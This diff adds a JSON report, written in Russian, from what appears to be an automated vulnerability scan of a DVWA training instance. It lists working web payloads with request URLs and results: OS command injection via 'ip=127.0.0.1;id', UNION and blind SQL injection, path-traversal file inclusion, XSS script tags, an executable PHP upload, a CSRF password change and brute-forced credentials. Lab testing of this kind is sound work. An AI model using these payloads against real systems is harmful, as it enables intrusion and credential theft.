@@ -1,0 +1,599 @@
+{
+  "target": "http://194.247.183.45:8081",
+  "level": "medium",
+  "session": "ses_dbebcc0deffe1uzENjYzbtSU4h",
+  "checked_at": "2026-12-04T13:34:15Z",
+  "login": true,
+  "modules": [
+    {
+      "module": "brute",
+      "attempts": 7,
+      "found": true,
+      "baseline_denied": true
+    },
+    {
+      "module": "exec",
+      "injection": true,
+      "baseline_clean": true
+    },
+    {
+      "module": "csrf",
+      "token_required": false,
+      "changed": true
+    },
+    {
+      "module": "fi",
+      "lfi": true,
+      "baseline_clean": true
+    },
+    {
+      "module": "upload",
+      "uploaded": true,
+      "executable": true,
+      "file": "dvwa_probe_1796391262.php",
+      "cleaned": true
+    },
+    {
+      "module": "sqli",
+      "union": true,
+      "baseline_clean": true
+    },
+    {
+      "module": "sqli_blind",
+      "boolean_diff": true
+    },
+    {
+      "module": "xss_r",
+      "reflected": true,
+      "baseline_clean": true
+    },
+    {
+      "module": "xss_s",
+      "stored": true
+    },
+    {
+      "module": "xss_d",
+      "dom_sink": true
+    },
+    {
+      "module": "csp",
+      "header": "script-src 'self' https://pastebin.com  example.com code.jquery.com https://ssl.google-analytics.com ;",
+      "weak_hosts": [
+        "pastebin.com",
+        "code.jquery.com",
+        "example.com"
+      ]
+    },
+    {
+      "module": "javascript",
+      "bypass": true,
+      "has_client_validation": true
+    },
+    {
+      "module": "weak_id",
+      "ids": [
+        "1",
+        "2",
+        "3"
+      ],
+      "sequential": true,
+      "md5_timestamp": false
+    },
+    {
+      "module": "captcha",
+      "checked": false,
+      "reason": "reCAPTCHA keys are empty in config/config.inc.php"
+    }
+  ],
+  "findings": [
+    {
+      "id": "brute_force",
+      "title": "Подбор пароля без блокировки и задержки (DVWA brute)",
+      "severity": "medium",
+      "cwe": "CWE-307",
+      "cvss": 5.3,
+      "endpoint": "/vulnerabilities/brute/",
+      "note": "Серия из 7 попыток входа не заблокирована; пароль admin найден (password).",
+      "description": "Модуль Brute Force принимает неограниченное число попыток без задержки, блокировки и CAPTCHA. Пароль администратора подобран за 7 попыток.",
+      "evidence": {
+        "request_id": "req_2414358f4001EWnzSKAlpAduzl",
+        "path": "/vulnerabilities/brute/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/brute/?username=admin&password=password&Login=Login",
+        "status": 200,
+        "bytes": 4413,
+        "marker_hits": [
+          "password"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/brute/",
+        "Отправить последовательно 7 паролей",
+        "Убедиться, что блокировки нет и вход выполнен"
+      ]
+    },
+    {
+      "id": "command_injection",
+      "title": "Внедрение команд ОС в модуле exec",
+      "severity": "high",
+      "cwe": "CWE-78",
+      "cvss": 9.8,
+      "endpoint": "/vulnerabilities/exec/",
+      "note": "Параметр ip=127.0.0.1;id выполнил id: uid=33(www-data).",
+      "description": "Поле ping подставляет пользовательский ввод в shell без экранирования. Разделитель ';' позволяет выполнить произвольную команду от www-data.",
+      "evidence": {
+        "request_id": "req_241435909001BlC2TKhnrbvOM6",
+        "path": "/vulnerabilities/exec/",
+        "method": "POST",
+        "url": "http://194.247.183.45:8081/vulnerabilities/exec/",
+        "status": 200,
+        "bytes": 4653,
+        "marker_hits": [
+          "uid=33(www-data)"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/exec/",
+        "Ввести ip=127.0.0.1;id",
+        "Нажать Submit",
+        "В ответе появляется вывод команды id"
+      ]
+    },
+    {
+      "id": "csrf",
+      "title": "CSRF: смена пароля без токена (DVWA CSRF)",
+      "severity": "medium",
+      "cwe": "CWE-352",
+      "cvss": 6.5,
+      "endpoint": "/vulnerabilities/csrf/",
+      "note": "GET-запрос сменил пароль пользователя pablo без CSRF-токена.",
+      "description": "Смена пароля выполняется GET-запросом и не требует CSRF-токена, поэтому сторонний сайт может сменить пароль жертвы.",
+      "evidence": {
+        "request_id": "req_24143592e001kWA7nFRvjBWYIZ",
+        "path": "/vulnerabilities/csrf/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/csrf/?password_new=letmein&password_conf=letmein&Change=Change",
+        "status": 200,
+        "bytes": 4297,
+        "marker_hits": [
+          "Password Changed"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Авторизоваться как pablo",
+        "Открыть ссылку /vulnerabilities/csrf/?password_new=...&Change=Change",
+        "Пароль меняется без подтверждения"
+      ]
+    },
+    {
+      "id": "lfi",
+      "title": "Локальное включение файла (LFI) в модуле fi",
+      "severity": "high",
+      "cwe": "CWE-98",
+      "cvss": 8.8,
+      "endpoint": "/vulnerabilities/fi/",
+      "note": "Параметр page=../../hackable/flags/fi.php включил содержимое файла /var/www/html/hackable/flags/fi.php.",
+      "description": "Параметр page передаётся в include() без нормализации пути. Чтение локальных файлов подтверждено выводом hackable/flags/fi.php.",
+      "evidence": {
+        "request_id": "req_24143593d001SA9lPRYxXJXXCx",
+        "path": "/vulnerabilities/fi/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/fi/?page=..%2F..%2Fhackable%2Fflags%2Ffi.php",
+        "status": 200,
+        "bytes": 3601,
+        "marker_hits": [
+          "Bond. James Bond",
+          "LINE HIDDEN"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/fi/",
+        "Передать page=../../hackable/flags/fi.php",
+        "В ответе появляется содержимое файла (цитаты из fi.php)"
+      ]
+    },
+    {
+      "id": "unrestricted_upload",
+      "title": "Загрузка исполняемого PHP-файла и его выполнение (DVWA upload)",
+      "severity": "high",
+      "cwe": "CWE-434",
+      "cvss": 9.8,
+      "endpoint": "/vulnerabilities/upload/",
+      "note": "Файл dvwa_probe_1796391262.php загружен и выполнен по адресу http://194.247.183.45:8081/hackable/uploads/dvwa_probe_1796391262.php (ответ: DVWA_UPLOAD_OK).",
+      "description": "Модуль принимает файл с расширением .php без проверки типа и кладёт его в доступную по HTTP директорию hackable/uploads, что даёт выполнение кода.",
+      "evidence": {
+        "request_id": "req_241435974001UC6tXOm9a4qtZM",
+        "path": "/vulnerabilities/upload/",
+        "method": "POST",
+        "url": "http://194.247.183.45:8081/vulnerabilities/upload/",
+        "status": 200,
+        "bytes": 4275,
+        "marker_hits": [
+          "dvwa_probe_1796391262.php",
+          "uploaded"
+        ],
+        "access_url": "http://194.247.183.45:8081/hackable/uploads/dvwa_probe_1796391262.php",
+        "access_status": 200,
+        "access_executed": true,
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/upload/",
+        "Загрузить dvwa_probe_1796391262.php с содержимым <?php echo 'DVWA_UPLOAD_OK'; ?>",
+        "Открыть http://194.247.183.45:8081/hackable/uploads/dvwa_probe_1796391262.php",
+        "PHP-код выполняется"
+      ]
+    },
+    {
+      "id": "sqli",
+      "title": "SQL-инъекция с извлечением хешей паролей (DVWA sqli)",
+      "severity": "high",
+      "cwe": "CWE-89",
+      "cvss": 9.8,
+      "endpoint": "/vulnerabilities/sqli/",
+      "note": "UNION-инъекция в id вернула хеш пароля admin (5f4dcc3b...).",
+      "description": "Параметр id подставляется в SQL-запрос без параметризации. UNION SELECT по таблице users раскрывает логины и MD5-хеши всех учётных записей.",
+      "evidence": {
+        "request_id": "req_241435950001jnuLbigcm34aUK",
+        "path": "/vulnerabilities/sqli/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2Cpassword+FROM+users--+-&Submit=Submit",
+        "status": 200,
+        "bytes": 5228,
+        "marker_hits": [
+          "5f4dcc3b5aa765d61d8327deb882cf99",
+          "admin"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/sqli/",
+        "Ввести id=1' UNION SELECT user,password FROM users-- -",
+        "Нажать Submit",
+        "В таблице выводятся пользователи и MD5-хеши паролей"
+      ]
+    },
+    {
+      "id": "sqli_blind",
+      "title": "Слепая SQL-инъекция (boolean-based) в sqli_blind",
+      "severity": "high",
+      "cwe": "CWE-89",
+      "cvss": 8.8,
+      "endpoint": "/vulnerabilities/sqli_blind/",
+      "note": "id=1' AND '1'='1 → 'User ID exists'; id=1' AND '1'='2 → 'User ID is MISSING'.",
+      "description": "Ответ страницы зависит от истинности внедрённого условия, что позволяет побайтово извлекать данные через boolean-based blind SQLi.",
+      "evidence": {
+        "request_id": null,
+        "path": "/vulnerabilities/sqli_blind/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/sqli_blind/?id=1%27+AND+%271%27%3D%271&Submit=Submit",
+        "status": 200,
+        "bytes": 4561,
+        "marker_hits": [
+          "User ID exists"
+        ],
+        "ingest_http": 0
+      },
+      "steps": [
+        "Открыть /vulnerabilities/sqli_blind/",
+        "Ввести id=1' AND '1'='1",
+        "Ввести id=1' AND '1'='2",
+        "Ответы различаются: exists / MISSING"
+      ]
+    },
+    {
+      "id": "xss_reflected",
+      "title": "Отражённый XSS в параметре name (DVWA xss_r)",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "cvss": 6.1,
+      "endpoint": "/vulnerabilities/xss_r/",
+      "note": "Параметр name вернул тег без экранирования: <script>alert('DVWA_XSS_R')</script>.",
+      "description": "Значение параметра name выводится в <pre> без HTML-экранирования, поэтому JavaScript исполняется в контексте сайта.",
+      "evidence": {
+        "request_id": null,
+        "path": "/vulnerabilities/xss_r/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/xss_r/?name=%3Cscript%3Ealert%28%27DVWA_XSS_R%27%29%3C%2Fscript%3E",
+        "status": 200,
+        "bytes": 4391,
+        "marker_hits": [
+          "<script>alert('DVWA_XSS_R')</script>"
+        ],
+        "ingest_http": 0
+      },
+      "steps": [
+        "Открыть /vulnerabilities/xss_r/?name=<script>alert('DVWA_XSS_R')</script>",
+        "Тег <script> попадает в ответ без экранирования"
+      ]
+    },
+    {
+      "id": "xss_stored",
+      "title": "Хранимый XSS в гостевой книге (DVWA xss_s)",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "cvss": 6.1,
+      "endpoint": "/vulnerabilities/xss_s/",
+      "note": "Сообщение с тегом <script>alert('DVWA_XSS_S')</script> сохранено и выведено без экранирования.",
+      "description": "Сообщение гостевой книги сохраняется в БД и выводится без экранирования. Любой посетитель страницы исполнит внедрённый скрипт.",
+      "evidence": {
+        "request_id": null,
+        "path": "/vulnerabilities/xss_s/",
+        "method": "POST",
+        "url": "http://194.247.183.45:8081/vulnerabilities/xss_s/",
+        "status": 200,
+        "bytes": 5854,
+        "marker_hits": [
+          "<script>alert('DVWA_XSS_S')</script>"
+        ],
+        "ingest_http": 0
+      },
+      "steps": [
+        "Открыть /vulnerabilities/xss_s/",
+        "Ввести имя и сообщение <script>alert('DVWA_XSS_S')</script>",
+        "Нажать Sign Guestbook",
+        "Тег сохраняется и выводится в списке сообщений"
+      ]
+    },
+    {
+      "id": "xss_dom",
+      "title": "DOM XSS через параметр default (DVWA xss_d)",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "cvss": 6.1,
+      "endpoint": "/vulnerabilities/xss_d/",
+      "note": "Клиентский скрипт читает default= из location.href и вставляет его через document.write без экранирования (decodeURI(lang)).",
+      "description": "Источник (location.href) и сток (document.write) находятся в клиентском коде без обработки, поэтому полезная нагрузка в default= исполняется в DOM. Серверная сторона в этом не участвует, для подтверждения нужен браузер.",
+      "evidence": {
+        "request_id": null,
+        "path": "/vulnerabilities/xss_d/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/xss_d/?default=English",
+        "status": 200,
+        "bytes": 4808,
+        "marker_hits": [
+          "document.write",
+          "decodeURI(lang)",
+          "location.href"
+        ],
+        "ingest_http": 0
+      },
+      "steps": [
+        "Открыть /vulnerabilities/xss_d/?default=<script>alert(1)</script>",
+        "Скрипт страницы берёт значение из location.href",
+        "document.write вставляет его в DOM без экранирования"
+      ]
+    },
+    {
+      "id": "weak_csp",
+      "title": "Слабая Content-Security-Policy: разрешены внешние домены",
+      "severity": "low",
+      "cwe": "CWE-693",
+      "cvss": 3.7,
+      "endpoint": "/vulnerabilities/csp/",
+      "note": "CSP разрешает script-src с pastebin.com и code.jquery.com: script-src 'self' https://pastebin.com  example.com code.jquery.com https://ssl.google-analytics.com ;",
+      "description": "Политика CSP разрешает загрузку скриптов с внешних доменов (pastebin.com, code.jquery.com), что позволяет обойти защиту при XSS, разместив скрипт там.",
+      "evidence": {
+        "request_id": "req_2414359b40011GBtSvZKaIN5kH",
+        "path": "/vulnerabilities/csp/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/csp/",
+        "status": 200,
+        "bytes": 4223,
+        "marker_hits": [
+          "pastebin.com",
+          "code.jquery.com",
+          "example.com"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/csp/",
+        "Посмотреть заголовок Content-Security-Policy",
+        "В script-src перечислены внешние домены pastebin.com и code.jquery.com"
+      ]
+    },
+    {
+      "id": "client_validation_bypass",
+      "title": "Обход клиентской валидации через параметр success (DVWA javascript)",
+      "severity": "low",
+      "cwe": "CWE-602",
+      "cvss": 3.7,
+      "endpoint": "/vulnerabilities/javascript/",
+      "note": "Запрос ?success=1 сразу вернул страницу успеха, минуя проверку фразы в JS.",
+      "description": "Проверка секретной фразы выполняется только в JavaScript на клиенте. Прямой запрос с параметром success=1 обходит её без знания фразы.",
+      "evidence": {
+        "request_id": "req_2414359c5001dgwaCCR1ZKd6wi",
+        "path": "/vulnerabilities/javascript/",
+        "method": "GET",
+        "url": "http://194.247.183.45:8081/vulnerabilities/javascript/?success=1",
+        "status": 200,
+        "bytes": 8381,
+        "marker_hits": [
+          "Well done",
+          "success"
+        ],
+        "ingest_http": 202
+      },
+      "steps": [
+        "Открыть /vulnerabilities/javascript/",
+        "Перейти на /vulnerabilities/javascript/?success=1",
+        "Страница сообщает об успехе без ввода фразы"
+      ]
+    },
+    {
+      "id": "weak_session_id",
+      "title": "Предсказуемый идентификатор сессии (DVWA weak_id)",
+      "severity": "medium",
+      "cwe": "CWE-330",
+      "cvss": 5.3,
+      "endpoint": "/vulnerabilities/weak_id/",
+      "note": "Три запроса подряд выдали dvwaSession=1, 2, 3 — последовательный счётчик.",
+      "description": "Идентификатор сессии генерируется как простой инкрементный счётчик, поэтому его можно предсказать и подобрать сессию другого пользователя.",
+      "evidence": {
+        "request_id": null,
+        "path": "/vulnerabilities/weak_id/",
+        "method": "POST",
+        "url": "http://194.247.183.45:8081/vulnerabilities/weak_id/",
+        "status": 200,
+        "bytes": 3511,
+        "marker_hits": [
+          "1",
+          "2",
+          "3"
+        ],
+        "ingest_http": 0
+      },
+      "steps": [
+        "Открыть /vulnerabilities/weak_id/",
+        "Нажать Generate несколько раз",
+        "Заголовок Set-Cookie содержит dvwaSession=1,2,3..."
+      ]
+    }
+  ],
+  "registration": [
+    {
+      "title": "Подбор пароля без блокировки и задержки (DVWA brute)",
+      "description": "Модуль Brute Force принимает неограниченное число попыток без задержки, блокировки и CAPTCHA. Пароль администратора подобран за 7 попыток.",
+      "severity": "medium",
+      "cvss_score": 5.3,
+      "cwe_id": "CWE-307",
+      "endpoint": "/vulnerabilities/brute/",
+      "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/brute/?username=admin&password=password&Login=Login; улика req_2414358f4001EWnzSKAlpAduzl",
+      "evidence_request_ids": [
+        "req_2414358f4001EWnzSKAlpAduzl"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/brute/",
+        "Отправить последовательно 7 паролей",
+        "Убедиться, что блокировки нет и вход выполнен"
+      ]
+    },
+    {
+      "title": "Внедрение команд ОС в модуле exec",
+      "description": "Поле ping подставляет пользовательский ввод в shell без экранирования. Разделитель ';' позволяет выполнить произвольную команду от www-data.",
+      "severity": "high",
+      "cvss_score": 9.8,
+      "cwe_id": "CWE-78",
+      "endpoint": "/vulnerabilities/exec/",
+      "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/exec/; улика req_241435909001BlC2TKhnrbvOM6",
+      "evidence_request_ids": [
+        "req_241435909001BlC2TKhnrbvOM6"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/exec/",
+        "Ввести ip=127.0.0.1;id",
+        "Нажать Submit",
+        "В ответе появляется вывод команды id"
+      ]
+    },
+    {
+      "title": "CSRF: смена пароля без токена (DVWA CSRF)",
+      "description": "Смена пароля выполняется GET-запросом и не требует CSRF-токена, поэтому сторонний сайт может сменить пароль жертвы.",
+      "severity": "medium",
+      "cvss_score": 6.5,
+      "cwe_id": "CWE-352",
+      "endpoint": "/vulnerabilities/csrf/",
+      "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/csrf/?password_new=letmein&password_conf=letmein&Change=Change; улика req_24143592e001kWA7nFRvjBWYIZ",
+      "evidence_request_ids": [
+        "req_24143592e001kWA7nFRvjBWYIZ"
+      ],
+      "steps_to_reproduce": [
+        "Авторизоваться как pablo",
+        "Открыть ссылку /vulnerabilities/csrf/?password_new=...&Change=Change",
+        "Пароль меняется без подтверждения"
+      ]
+    },
+    {
+      "title": "Локальное включение файла (LFI) в модуле fi",
+      "description": "Параметр page передаётся в include() без нормализации пути. Чтение локальных файлов подтверждено выводом hackable/flags/fi.php.",
+      "severity": "high",
+      "cvss_score": 8.8,
+      "cwe_id": "CWE-98",
+      "endpoint": "/vulnerabilities/fi/",
+      "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/fi/?page=..%2F..%2Fhackable%2Fflags%2Ffi.php; улика req_24143593d001SA9lPRYxXJXXCx",
+      "evidence_request_ids": [
+        "req_24143593d001SA9lPRYxXJXXCx"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/fi/",
+        "Передать page=../../hackable/flags/fi.php",
+        "В ответе появляется содержимое файла (цитаты из fi.php)"
+      ]
+    },
+    {
+      "title": "Загрузка исполняемого PHP-файла и его выполнение (DVWA upload)",
+      "description": "Модуль принимает файл с расширением .php без проверки типа и кладёт его в доступную по HTTP директорию hackable/uploads, что даёт выполнение кода.",
+      "severity": "high",
+      "cvss_score": 9.8,
+      "cwe_id": "CWE-434",
+      "endpoint": "/vulnerabilities/upload/",
+      "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/upload/; улика req_241435974001UC6tXOm9a4qtZM",
+      "evidence_request_ids": [
+        "req_241435974001UC6tXOm9a4qtZM"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/upload/",
+        "Загрузить dvwa_probe_1796391262.php с содержимым <?php echo 'DVWA_UPLOAD_OK'; ?>",
+        "Открыть http://194.247.183.45:8081/hackable/uploads/dvwa_probe_1796391262.php",
+        "PHP-код выполняется"
+      ]
+    },
+    {
+      "title": "SQL-инъекция с извлечением хешей паролей (DVWA sqli)",
+      "description": "Параметр id подставляется в SQL-запрос без параметризации. UNION SELECT по таблице users раскрывает логины и MD5-хеши всех учётных записей.",
+      "severity": "high",
+      "cvss_score": 9.8,
+      "cwe_id": "CWE-89",
+      "endpoint": "/vulnerabilities/sqli/",
+      "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2Cpassword+FROM+users--+-&Submit=Submit; улика req_241435950001jnuLbigcm34aUK",
+      "evidence_request_ids": [
+        "req_241435950001jnuLbigcm34aUK"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/sqli/",
+        "Ввести id=1' UNION SELECT user,password FROM users-- -",
+        "Нажать Submit",
+        "В таблице выводятся пользователи и MD5-хеши паролей"
+      ]
+    },
+    {
+      "title": "Слабая Content-Security-Policy: разрешены внешние домены",
+      "description": "Политика CSP разрешает загрузку скриптов с внешних доменов (pastebin.com, code.jquery.com), что позволяет обойти защиту при XSS, разместив скрипт там.",
+      "severity": "low",
+      "cvss_score": 3.7,
+      "cwe_id": "CWE-693",
+      "endpoint": "/vulnerabilities/csp/",
+      "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/csp/; улика req_2414359b40011GBtSvZKaIN5kH",
+      "evidence_request_ids": [
+        "req_2414359b40011GBtSvZKaIN5kH"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/csp/",
+        "Посмотреть заголовок Content-Security-Policy",
+        "В script-src перечислены внешние домены pastebin.com и code.jquery.com"
+      ]
+    },
+    {
+      "title": "Обход клиентской валидации через параметр success (DVWA javascript)",
+      "description": "Проверка секретной фразы выполняется только в JavaScript на клиенте. Прямой запрос с параметром success=1 обходит её без знания фразы.",
+      "severity": "low",
+      "cvss_score": 3.7,
+      "cwe_id": "CWE-602",
+      "endpoint": "/vulnerabilities/javascript/",
+      "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/javascript/?success=1; улика req_2414359c5001dgwaCCR1ZKd6wi",
+      "evidence_request_ids": [
+        "req_2414359c5001dgwaCCR1ZKd6wi"
+      ],
+      "steps_to_reproduce": [
+        "Открыть /vulnerabilities/javascript/",
+        "Перейти на /vulnerabilities/javascript/?success=1",
+        "Страница сообщает об успехе без ввода фразы"
+      ]
+    }
+  ]
+}
